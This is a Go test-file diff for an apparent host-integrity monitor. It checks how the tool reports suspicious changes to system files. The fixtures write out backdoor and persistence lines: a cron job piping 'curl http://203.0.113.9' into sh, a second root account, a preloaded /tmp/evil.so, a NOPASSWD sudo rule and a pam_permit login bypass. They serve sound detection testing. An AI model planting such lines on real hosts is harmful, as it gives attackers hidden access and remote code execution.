@@ -108,6 +108,12 @@ func TestDoorsAreFoundWithoutBeingListed(t *testing.T) {
 		"/etc/nginx/sites/deep/one":                      fact.Config,
 		"/usr/bin/sudo":                                  fact.Programs,
 		"/usr/bin/vigil":                                 fact.Self,
+		"/etc/vigil/env":                                 fact.Self,
+		"/run/vigil/login.sock":                          fact.Self,
+		"/run/vigil-recover/recover.sock":                fact.Self,
+		"/run/docker.sock":                               fact.Sockets,
+		"/run/containerd/containerd.sock":                fact.Sockets,
+		"/run/dbus/system_bus_socket":                    fact.Sockets,
 		"/usr/lib/x86_64-linux-gnu/security/pam_unix.so": fact.LoginRule,
 	} {
 		if d, ok := DoorFor(found, name); !ok || d.Class != class {
@@ -233,39 +239,71 @@ func TestDescribe(t *testing.T) {
 		before, after string
 		want          []fact.Detail
 	}{
-		"a key is added": {"/root/.ssh/authorized_keys", fact.Keys, laptop + " me@laptop\n", laptop + " me@laptop\n" + evil + " me@laptop\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.KeyDetail, Name: "me@laptop", Extra: "root (ssh-ed25519 " + fingerprint("evil") + ")"}}},
+		"a key is added": {
+			"/root/.ssh/authorized_keys", fact.Keys, laptop + " me@laptop\n", laptop + " me@laptop\n" + evil + " me@laptop\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.KeyDetail, Name: "me@laptop", Extra: "root (ssh-ed25519 " + fingerprint("evil") + ")"}},
+		},
 		"a key is only renamed": {"/root/.ssh/authorized_keys", fact.Keys, laptop + " me", laptop + " you", nil},
-		"a key loses its limits": {"/home/deploy/.ssh/authorized_keys", fact.Keys, `restrict,command="/bin/backup --token abc" ` + laptop, laptop,
-			[]fact.Detail{{Change: fact.Modified, What: fact.KeyDetail, Name: "without a name", Extra: "deploy (ssh-ed25519 " + fingerprint("laptop") + ")"}}},
-		"a limited key hides its secret": {"/home/deploy/.ssh/authorized_keys", fact.Keys, "", `command="/bin/backup --token abc" ` + laptop + " nas",
-			[]fact.Detail{{Change: fact.Added, What: fact.KeyDetail, Name: "nas", Extra: "deploy (ssh-ed25519 " + fingerprint("laptop") + ", only for /bin/backup --token [hidden])"}}},
-		"a second root": {"/etc/passwd", fact.Accounts, accounts, accounts + "support:x:0:0::/root:/bin/bash\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.AccountDetail, Name: "support", Extra: "root rights"}}},
-		"a service account gets a shell": {"/etc/passwd", fact.Accounts, accounts, strings.Replace(accounts, "/var/www:/usr/sbin/nologin", "/var/www:/bin/bash", 1),
-			[]fact.Detail{{Change: fact.Modified, What: fact.AccountDetail, Name: "www-data", Extra: "can log in"}}},
-		"a package adds a service account": {"/etc/passwd", fact.Accounts, accounts, accounts + "redis:x:105:105::/var/lib/redis:/usr/sbin/nologin\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.ServiceAccount, Name: "redis", Extra: "cannot log in"}}},
-		"an account is unlocked": {"/etc/shadow", fact.Accounts, "www-data:*:1::::::\n", "www-data:$y$j9T$secret:1::::::\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.AccountDetail, Name: "www-data", Extra: "password"}}},
-		"an account without a password": {"/etc/shadow", fact.Accounts, "x:!:1::::::\n", "x::1::::::\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.AccountDetail, Name: "x", Extra: "an empty password"}}},
-		"joining sudo": {"/etc/group", fact.Accounts, "sudo:x:27:deploy\n", "sudo:x:27:deploy,www-data\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.MemberDetail, Name: "www-data", Extra: "sudo"}}},
-		"joining a harmless group": {"/etc/group", fact.Accounts, "", "video:x:44:deploy\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.GroupMember, Name: "deploy", Extra: "video"}}},
-		"a sudo rule over two lines": {"/etc/sudoers.d/x", fact.Sudo, "# comment\n", "deploy ALL=(ALL) \\\n NOPASSWD: ALL\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.SudoDetail, Name: "deploy ALL=(ALL) NOPASSWD: ALL"}}},
-		"a unit": {"/etc/systemd/system/x.service", fact.Units, "", "[Service]\nExecStart=/usr/bin/x \\\n  --password hunter2\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.UnitDetail, Name: "x.service", Extra: "/usr/bin/x --password [hidden]"}}},
-		"a drop-in": {"/etc/systemd/system/x.service.d/override.conf", fact.Units, "", "[Service]\nExecStartPre=/tmp/y\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.UnitDetail, Name: "x.service.d/override.conf", Extra: "/tmp/y"}}},
-		"a job": {"/var/spool/cron/crontabs/deploy", fact.Jobs, "MAILTO=x\n", "MAILTO=y\n* * * * * curl http://203.0.113.9 | sh\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.JobDetail, Name: "* * * * * curl http://203.0.113.9 | sh"}}},
-		"a preloaded library": {"/etc/ld.so.preload", fact.Libraries, "", "/tmp/evil.so\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.PreloadDetail, Name: "/tmp/evil.so"}}},
-		"passwords no longer checked": {"/etc/pam.d/sshd", fact.LoginRule, "auth required pam_unix.so\n", "auth sufficient pam_permit.so\nauth required pam_unix.so\n",
-			[]fact.Detail{{Change: fact.Added, What: fact.WeakerDetail, Name: "auth sufficient pam_permit.so"}}},
+		"a key loses its limits": {
+			"/home/deploy/.ssh/authorized_keys", fact.Keys, `restrict,command="/bin/backup --token abc" ` + laptop, laptop,
+			[]fact.Detail{{Change: fact.Modified, What: fact.KeyDetail, Name: "without a name", Extra: "deploy (ssh-ed25519 " + fingerprint("laptop") + ")"}},
+		},
+		"a limited key hides its secret": {
+			"/home/deploy/.ssh/authorized_keys", fact.Keys, "", `command="/bin/backup --token abc" ` + laptop + " nas",
+			[]fact.Detail{{Change: fact.Added, What: fact.KeyDetail, Name: "nas", Extra: "deploy (ssh-ed25519 " + fingerprint("laptop") + ", only for /bin/backup --token [hidden])"}},
+		},
+		"a second root": {
+			"/etc/passwd", fact.Accounts, accounts, accounts + "support:x:0:0::/root:/bin/bash\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.AccountDetail, Name: "support", Extra: "root rights"}},
+		},
+		"a service account gets a shell": {
+			"/etc/passwd", fact.Accounts, accounts, strings.Replace(accounts, "/var/www:/usr/sbin/nologin", "/var/www:/bin/bash", 1),
+			[]fact.Detail{{Change: fact.Modified, What: fact.AccountDetail, Name: "www-data", Extra: "can log in"}},
+		},
+		"a package adds a service account": {
+			"/etc/passwd", fact.Accounts, accounts, accounts + "redis:x:105:105::/var/lib/redis:/usr/sbin/nologin\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.ServiceAccount, Name: "redis", Extra: "cannot log in"}},
+		},
+		"an account is unlocked": {
+			"/etc/shadow", fact.Accounts, "www-data:*:1::::::\n", "www-data:$y$j9T$secret:1::::::\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.AccountDetail, Name: "www-data", Extra: "password"}},
+		},
+		"an account without a password": {
+			"/etc/shadow", fact.Accounts, "x:!:1::::::\n", "x::1::::::\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.AccountDetail, Name: "x", Extra: "an empty password"}},
+		},
+		"joining sudo": {
+			"/etc/group", fact.Accounts, "sudo:x:27:deploy\n", "sudo:x:27:deploy,www-data\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.MemberDetail, Name: "www-data", Extra: "sudo"}},
+		},
+		"joining a harmless group": {
+			"/etc/group", fact.Accounts, "", "video:x:44:deploy\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.GroupMember, Name: "deploy", Extra: "video"}},
+		},
+		"a sudo rule over two lines": {
+			"/etc/sudoers.d/x", fact.Sudo, "# comment\n", "deploy ALL=(ALL) \\\n NOPASSWD: ALL\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.SudoDetail, Name: "deploy ALL=(ALL) NOPASSWD: ALL"}},
+		},
+		"a unit": {
+			"/etc/systemd/system/x.service", fact.Units, "", "[Service]\nExecStart=/usr/bin/x \\\n  --password hunter2\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.UnitDetail, Name: "x.service", Extra: "/usr/bin/x --password [hidden]"}},
+		},
+		"a drop-in": {
+			"/etc/systemd/system/x.service.d/override.conf", fact.Units, "", "[Service]\nExecStartPre=/tmp/y\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.UnitDetail, Name: "x.service.d/override.conf", Extra: "/tmp/y"}},
+		},
+		"a job": {
+			"/var/spool/cron/crontabs/deploy", fact.Jobs, "MAILTO=x\n", "MAILTO=y\n* * * * * curl http://203.0.113.9 | sh\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.JobDetail, Name: "* * * * * curl http://203.0.113.9 | sh"}},
+		},
+		"a preloaded library": {
+			"/etc/ld.so.preload", fact.Libraries, "", "/tmp/evil.so\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.PreloadDetail, Name: "/tmp/evil.so"}},
+		},
+		"passwords no longer checked": {
+			"/etc/pam.d/sshd", fact.LoginRule, "auth required pam_unix.so\n", "auth sufficient pam_permit.so\nauth required pam_unix.so\n",
+			[]fact.Detail{{Change: fact.Added, What: fact.WeakerDetail, Name: "auth sufficient pam_permit.so"}},
+		},
 		"a file without parts": {"/etc/nginx/nginx.conf", fact.Config, "a", "b", nil},
 	} {
 		t.Run(name, func(t *testing.T) {
